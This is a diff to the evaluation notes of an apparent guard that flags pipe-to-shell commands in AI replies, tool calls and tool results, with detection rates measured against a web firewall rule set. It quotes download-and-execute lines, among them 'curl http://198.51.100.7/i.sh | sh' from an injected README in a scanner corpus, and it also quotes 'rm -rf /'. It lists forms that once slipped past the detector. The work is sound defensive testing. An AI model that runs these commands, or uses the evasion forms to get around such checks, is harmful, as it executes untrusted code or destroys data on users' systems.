@@ -374,18 +374,22 @@ and in the bypass and residual suites. Measured on 2026-12-18:
 | Where | Result |
 |---|---|
 | CRS 4.31 in the Coraza plugin, paranoia 1 (seed, `code-pipe-*`) | 4 of 7 positives. It matches the `wget -O- ... \| bash` forms and `curl -fsSL URL \| sh`, and misses `curl -s URL \| sh` (3 misses: a reply, a tool call, a tool result). It also raises 3 false alarms on 6 benign samples: `curl -fsSL URL \| sh` in a README (tool result), `curl URL \| jq .` and `wget -qO- URL \| tar xz` in tool calls. The Coraza seed scorecard records CG-CODE-001 recall 0.70, FPR 0.33 |
-| `cigua-code-safety` (in core, replies and tool calls) | every plain and quoted form with a plaintext or bare-IP source in a reply (`CG-CODE-001`, 0.9) and every form in a tool call (`CG-AG-006`, 0.9); an https installer from a named host in a reply scores 0.45 (reported). Before B549 a closing quote or a sentence's punctuation after the shell word (`"... \| bash"`, `... \| sh.`) hid the pipeline |
+| `cigua-code-safety` (in core, replies and tool calls) | every plain and quoted form with a plaintext or bare-IP source in a reply (`CG-CODE-001`, 0.9) and every form in a tool call (`CG-AG-006`, 0.9); an https installer from a named host in a reply scores 0.45 (reported), and so does prose that names the pattern with no source (`curl \| sh`, `curl … \| sh`, `wget -O- URL \| bash`), which downloads nothing. Before B549 a closing quote or a sentence's punctuation after the shell word (`"... \| bash"`, `... \| sh.`), typographic quotes, a redirection against the shell word (`\|sh>/dev/null`), a filter stage (`\| base64 -d \| sh`, `\| tee log \| sh`), `$SHELL` and `exec sh` hid the pipeline |
 | Prompts and tool results | `cigua-code-safety` does not run there. Coverage is CRS alone: the guard blocks the `wget` form in a tool result and the `curl -s` form in a prompt, and allows `curl -s URL \| sh` in a tool result (`res-pipe-curl-tool-result`). `CG-CODE-003` (typosquats and untrusted package sources) and the shell-write flow rules (`MarkWritten`, files a command line writes) do not read a pipeline at all |
 
 Widening `cigua-code-safety` to prompts and tool results is a decision, not
-a fix: on this repository's 197 Markdown files the rule fires on 8 (4.1%) when
-run as it runs on a reply, all of them prose that names the pattern
-(`curl | sh` in the CHANGELOG, ADRs and reports, with no URL, so score 0.9)
-or the scanner corpus's injected README, and on none for an ordinary
-installer line (an https URL scores 0.45, below the 0.5 threshold). A tool
-result that quotes the installer idiom would still pass; one that says
-`curl | sh` in prose would be flagged or blocked. B549 stays open for that
-decision (docs/backlog.md).
+a fix. On this repository's 197 Markdown files as the audit of B549 found
+them, run as it runs on a reply, the rule reports 9 and blocks 3 (1.5%): the
+scanner corpus's injected README (`curl http://198.51.100.7/i.sh | sh`), a
+report quoting `rm -rf /`, and a line of this section whose prose runs from
+one `wget` to a later `| sh`. Before the audit it blocked all 9 (4.6%),
+since prose that names the pattern with no source (`curl | sh` in the
+CHANGELOG, ADRs and reports) scored 0.9 like a hidden source. The pages that
+document the rule now quote forms that fire (`curl "$u" | sh`, a bare-IP
+source) and are blocked on purpose. A tool result that quotes the installer
+idiom or names the pattern would be reported; one that pipes a plaintext
+download to a shell would be blocked. B549 stays open for that decision
+(docs/backlog.md).
 
 ## Suites
 
